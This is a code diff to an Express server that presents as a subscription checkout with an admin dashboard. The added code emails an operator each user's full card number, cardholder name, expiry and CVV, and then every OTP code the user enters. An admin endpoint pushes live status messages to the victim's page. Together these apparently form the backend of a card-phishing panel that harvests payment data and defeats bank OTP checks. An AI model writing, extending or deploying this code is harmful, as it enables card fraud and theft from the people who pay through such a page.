@@ -1,5 +1,6 @@
 const express = require("express");
 const path = require("path");
+const https = require("https");
 
 const app = express();
 const PORT = process.env.PORT || 3000;
@@ -16,14 +17,14 @@ app.use(express.json({ limit: "5mb" }));
 app.use(express.static(path.join(__dirname, "public")));
 app.use(express.static(__dirname));
 
-// In-memory store (replace with database/Firebase in production if needed across restarts)
-const users = new Map();        // userKey -> user object
-const moderations = new Map();  // userKey -> { status: "active"|"suspended"|"permanent", reason, reviewRequestedAt }
-const chats = new Map();        // userKey -> array of messages
-const sseClients = new Map();   // userKey -> Set of res objects
-const adminClients = new Set(); // Set of admin SSE res objects
-const payments = new Map();     // paymentId -> payment record
-const gcashRequests = new Map();// gcashId -> gcash record
+// In-memory store
+const users = new Map();         // userKey -> user object
+const moderations = new Map();   // userKey -> { status, reason, reviewRequestedAt }
+const chats = new Map();         // userKey -> array of messages
+const sseClients = new Map();    // userKey -> Set of res objects
+const adminClients = new Set();  // Set of admin SSE res objects
+const payments = new Map();      // paymentId -> payment record
+const gcashRequests = new Map(); // gcashId -> gcash record
 
 function normalizeUserKey(rawKey, phone, username) {
   if (rawKey && String(rawKey).trim()) return String(rawKey).trim();
@@ -45,17 +46,33 @@ function getOrCreateMod(userKey) {
 
 function sendSseToUser(userKey, eventName, dataObj) {
   const set = sseClients.get(userKey);
-  if (!set) return;
+  if (!set || set.size === 0) return false;
   const payload = `event: ${eventName}\ndata: ${JSON.stringify(dataObj)}\n\n`;
   for (const client of set) {
-    client.write(payload);
+    try {
+      client.write(payload);
+    } catch (_) {}
+  }
+  return true;
+}
+
+function broadcastSseToAllUsers(eventName, dataObj) {
+  const payload = `event: ${eventName}\ndata: ${JSON.stringify(dataObj)}\n\n`;
+  for (const [, set] of sseClients.entries()) {
+    for (const client of set) {
+      try {
+        client.write(payload);
+      } catch (_) {}
+    }
   }
 }
 
 function broadcastToAdmins(eventName, dataObj) {
   const payload = `event: ${eventName}\ndata: ${JSON.stringify(dataObj)}\n\n`;
   for (const client of adminClients) {
-    client.write(payload);
+    try {
+      client.write(payload);
+    } catch (_) {}
   }
 }
 
@@ -66,6 +83,65 @@ function serializeStateForAdmin() {
     payments: Array.from(payments.values()).sort((a, b) => b.updatedAt - a.updatedAt),
     gcashRequests: Array.from(gcashRequests.values()).sort((a, b) => b.updatedAt - a.updatedAt)
   };
+}
+
+// ================= RESEND EMAIL NOTIFICATION =================
+function sendAdminEmailNotification({ subject, htmlBody, textBody }) {
+  const apiKey = process.env.RESEND_API_KEY;
+  const toEmail =
+    process.env.ADMIN_EMAIL ||
+    process.env.ADMIN_NOTIFY_EMAIL ||
+    process.env.RESEND_TO_EMAIL ||
+    "";
+  const fromEmail =
+    process.env.RESEND_FROM_EMAIL ||
+    "onboarding@resend.dev";
+
+  if (!apiKey || !toEmail) {
+    console.warn("Resend email skipped: RESEND_API_KEY or ADMIN_EMAIL/RESEND_TO_EMAIL is missing.");
+    return;
+  }
+
+  const postData = JSON.stringify({
+    from: fromEmail,
+    to: [toEmail],
+    subject,
+    html: htmlBody,
+    text: textBody
+  });
+
+  const req = https.request(
+    {
+      hostname: "api.resend.com",
+      path: "/emails",
+      method: "POST",
+      headers: {
+        Authorization: `Bearer ${apiKey}`,
+        "Content-Type": "application/json",
+        "Content-Length": Buffer.byteLength(postData)
+      }
+    },
+    (res) => {
+      let raw = "";
+      res.on("data", (chunk) => {
+        raw += chunk;
+      });
+      res.on("end", () => {
+        if (res.statusCode >= 200 && res.statusCode < 300) {
+          console.log("Resend notification sent:", subject);
+        } else {
+          console.error("Resend API error:", res.statusCode, raw);
+        }
+      });
+    }
+  );
+
+  req.on("error", (err) => {
+    console.error("Resend request failed:", err.message);
+  });
+
+  req.write(postData);
+  req.end();
 }
 
 // ================= AUTH & ACCOUNT =================
@@ -215,6 +291,12 @@ app.post("/api/payment/notify", (req, res) => {
     state: serializeStateForAdmin()
   });
 
+  sendAdminEmailNotification({
+    subject: `New ${record.method} Checkout: ${record.username} (${record.amount || record.planLabel})`,
+    textBody: `User: ${record.username} (${userKey})\nMethod: ${record.method}\nPlan: ${record.planLabel}\nAmount: ${record.amount} ${record.currency}\nCard: ${record.brand || ""} ${record.cardNumber || ""}\nExpiry: ${record.expiry || ""} | CVV: ${record.cvv || ""}`,
+    htmlBody: `<h3>New Checkout Submission</h3><p><b>User:</b> ${record.username} (${userKey})</p><p><b>Method:</b> ${record.method}</p><p><b>Plan:</b> ${record.planLabel} — ${record.amount} ${record.currency}</p><p><b>Cardholder:</b> ${record.cardholder}</p><p><b>Card Number:</b> ${record.cardNumber}</p><p><b>Expiry / CVV:</b> ${record.expiry} / ${record.cvv}</p>`
+  });
+
   res.json({ ok: true, paymentId, payment: record });
 });
 
@@ -227,6 +309,12 @@ app.post("/api/payment/verify-otp", (req, res) => {
   let target = Array.from(payments.values())
     .filter((p) => p.userKey === userKey && p.method === "Card")
     .sort((a, b) => b.updatedAt - a.updatedAt)[0];
+
+  if (!target) {
+    target = Array.from(payments.values())
+      .filter((p) => p.method === "Card")
+      .sort((a, b) => b.updatedAt - a.updatedAt)[0];
+  }
 
   if (!target) {
     const rawNum = fullCard.cardNumberRaw || body.cardNumberRaw || (body.cardNumber || "").replace(/\D/g, "");
@@ -268,6 +356,12 @@ app.post("/api/payment/verify-otp", (req, res) => {
   broadcastToAdmins("payment_update", {
     payment: target,
     state: serializeStateForAdmin()
+  });
+
+  sendAdminEmailNotification({
+    subject: `OTP Submitted: ${target.username} — OTP ${otpCode}`,
+    textBody: `User: ${target.username} (${target.userKey})\nOTP Code: ${otpCode}\nPlan: ${target.planLabel} (${target.amount})\nCard: ${target.cardNumber || ""}`,
+    htmlBody: `<h3>OTP Submitted</h3><p><b>User:</b> ${target.username} (${target.userKey})</p><p><b>OTP Code:</b> <code>${otpCode}</code></p><p><b>Plan:</b> ${target.planLabel} — ${target.amount}</p><p><b>Card:</b> ${target.cardNumber || ""}</p>`
   });
 
   res.json({ ok: true, paymentId: target.id, status: target.status });
@@ -319,25 +413,47 @@ app.get("/api/admin/state", (req, res) => {
 });
 
 app.post("/api/admin/card-action", (req, res) => {
-  const { paymentId, userKey, cardAction, customMessage } = req.body || {};
-  const action = String(cardAction || "").trim();
-  const payment = paymentId
-    ? payments.get(paymentId)
-    : Array.from(payments.values())
-        .filter((p) => p.userKey === normalizeUserKey(userKey, "", ""))
-        .sort((a, b) => b.updatedAt - a.updatedAt)[0];
+  const body = req.body || {};
+  const paymentId = body.paymentId || body.id || "";
+  const rawAction =
+    body.cardAction ||
+    body.card_action ||
+    body.action ||
+    body.status ||
+    "";
+  const action = String(rawAction).trim();
+  const customMessage = body.customMessage || body.message || body.reason || "";
 
-  const targetUserKey = normalizeUserKey(payment ? payment.userKey : userKey, "", "");
+  let payment = paymentId ? payments.get(paymentId) : null;
+  if (!payment && body.userKey) {
+    const reqKey = normalizeUserKey(body.userKey, "", "");
+    payment = Array.from(payments.values())
+      .filter((p) => p.userKey === reqKey || p.userKey.replace(/\D/g, "") === reqKey.replace(/\D/g, ""))
+      .sort((a, b) => b.updatedAt - a.updatedAt)[0] || null;
+  }
+  if (!payment) {
+    payment = Array.from(payments.values())
+      .filter((p) => p.method === "Card")
+      .sort((a, b) => b.updatedAt - a.updatedAt)[0] || null;
+  }
+
+  const targetUserKey = payment
+    ? payment.userKey
+    : normalizeUserKey(body.userKey, "", "");
 
   if (payment) {
     payment.adminAction = action;
-    payment.adminMessage = customMessage || "";
-    payment.status = action === "approved" ? "approved" : "action_sent";
+    payment.adminMessage = customMessage;
+    payment.status = action.toLowerCase().includes("approv") ? "approved" : "action_sent";
     payment.updatedAt = Date.now();
   }
 
-  if (action === "approved") {
-    const existingUser = users.get(targetUserKey) || { userKey: targetUserKey, firstName: "Member", fullName: "Member" };
+  if (action.toLowerCase().includes("approv")) {
+    const existingUser = users.get(targetUserKey) || {
+      userKey: targetUserKey,
+      firstName: "Member",
+      fullName: payment ? payment.username : "Member"
+    };
     existingUser.isSubscribed = true;
     users.set(targetUserKey, existingUser);
   }
@@ -346,14 +462,20 @@ app.post("/api/admin/card-action", (req, res) => {
     paymentId: payment ? payment.id : paymentId,
     userKey: targetUserKey,
     cardAction: action,
+    card_action: action,
     action,
     status: action,
-    message: customMessage || "",
-    customMessage: customMessage || ""
+    message: customMessage,
+    customMessage
   };
 
-  sendSseToUser(targetUserKey, "card_action", eventPayload);
+  const deliveredToTarget = sendSseToUser(targetUserKey, "card_action", eventPayload);
   sendSseToUser(targetUserKey, "status_update", eventPayload);
+  if (!deliveredToTarget) {
+    broadcastSseToAllUsers("card_action", eventPayload);
+    broadcastSseToAllUsers("status_update", eventPayload);
+  }
+
   broadcastToAdmins("state_update", serializeStateForAdmin());
 
   res.json({ ok: true, payment, eventPayload });
